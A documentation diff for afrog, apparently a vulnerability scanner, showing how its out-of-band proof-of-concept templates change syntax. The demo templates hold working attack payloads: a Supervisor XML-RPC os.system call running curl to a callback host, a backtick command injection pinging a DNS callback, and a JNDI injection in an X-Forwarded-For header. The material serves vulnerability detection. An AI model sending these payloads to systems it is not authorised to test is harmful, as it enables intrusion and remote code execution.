@@ -194,27 +194,16 @@ expression: r0()
 
 # OOB (Out of Band) Demo
 
-### oob()
-`oob()` The POC used to execute commands without echo calls the external link platform and requests the external link platform after waiting for a few seconds to verify whether the signal for command execution is successfully received.
+### OOB
+OOB (Out-of-Band) is used to verify "no-output" exploits: make the target access an external URL first, then query the OOB platform for hit records.
 
-Oob() vulnerability verification requires configuring the oob() environment, [Configuration Tutorial](https://github.com/zan8in/afrog?tab=readme-ov-file#ceye-configuration)
+OOB verification requires configuring the OOB environment, [Configuration Tutorial](https://github.com/zan8in/afrog?tab=readme-ov-file#ceye-configuration)
 
-Basic usage
+The PoC provides the `oob` variable by default, so you don't need to initialize it in `set:`.
 
-`set` declares two variables
-
-`oob`: Initialize an OOB object
-
-`oobHTTP`: The URL of the OOB object, such as http://xxxxxx.xxyyy.ceye.io, is generally used for curl {{oobHTTP}} operations
-
-`oobDNS`: The host of the OOB object, such as xxyy.ceye.io, is generally used for ping {{oobDNS}} operations
-
-```
-set:
-  oob: oob()
-  oobHTTP: oob.HTTP
-  oobDNS: oob.DNS
-```
+- `{{oob.HTTP}}`: OOB HTTP URL, usually used for `curl {{oob.HTTP}}`
+- `{{oob.DNS}}`: OOB DNS domain, usually used for `ping {{oob.DNS}}`
+- `oobWait(oob, protocol, timeout)`: wait for OOB hit (`protocol` can be `oob.ProtocolHTTP/oob.ProtocolDNS` or `"http"/"dns"`)
 
 #### OOB HTTP
 
@@ -225,10 +214,6 @@ info:
   name: OOB HTTP Demo
   author: zan8in
   severity: info
-
-set:
-  oob: oob()
-  oobHTTP: oob.HTTP
 rules:
   r0:
     request:
@@ -240,11 +225,11 @@ rules:
           <methodName>supervisor.supervisord.options.warnings.linecache.os.system</methodName>
           <params>
           <param>
-          <string>curl {{oobHTTP}}</string>
+          <string>curl {{oob.HTTP}}</string>
           </param>
           </params>
         </methodCall>
-    expression: oobCheck(oob, oob.ProtocolHTTP, 3)
+    expression: oobWait(oob, oob.ProtocolHTTP, 3)
 expression: r0()
 ```
 request package
@@ -273,16 +258,12 @@ info:
   name: OOB DNS Demo
   author: zan8in
   severity: info
-
-set:
-  oob: oob()
-  oobDNS: oob.DNS
 rules:
   r0:
     request:
       method: GET
-      path: /cmd=`ping {{oobDNS}}`
-    expression: oobCheck(oob, oob.ProtocolDNS, 3)
+      path: /cmd=`ping {{oob.DNS}}`
+    expression: oobWait(oob, oob.ProtocolDNS, 5)
 expression: r0()
 ```
 request package
@@ -301,18 +282,14 @@ info:
   name: OOB JNDI Demo
   author: zan8in
   severity: info
-
-set:
-  oob: oob()
-  oobDNS: oob.DNS
 rules:
   r0:
     request:
       method: GET
       path: /websso/SAML2/SSO/vsphere.local?SAMLRequest=
       headers:
-        X-Forwarded-For: "${jndi://{{oobDNS}}}"
-    expression: oobCheck(oob, oob.ProtocolDNS, 3)
+        X-Forwarded-For: "${jndi://{{oob.DNS}}}"
+    expression: oobWait(oob, oob.ProtocolDNS, 5)
 expression: r0()
 ```
 request package
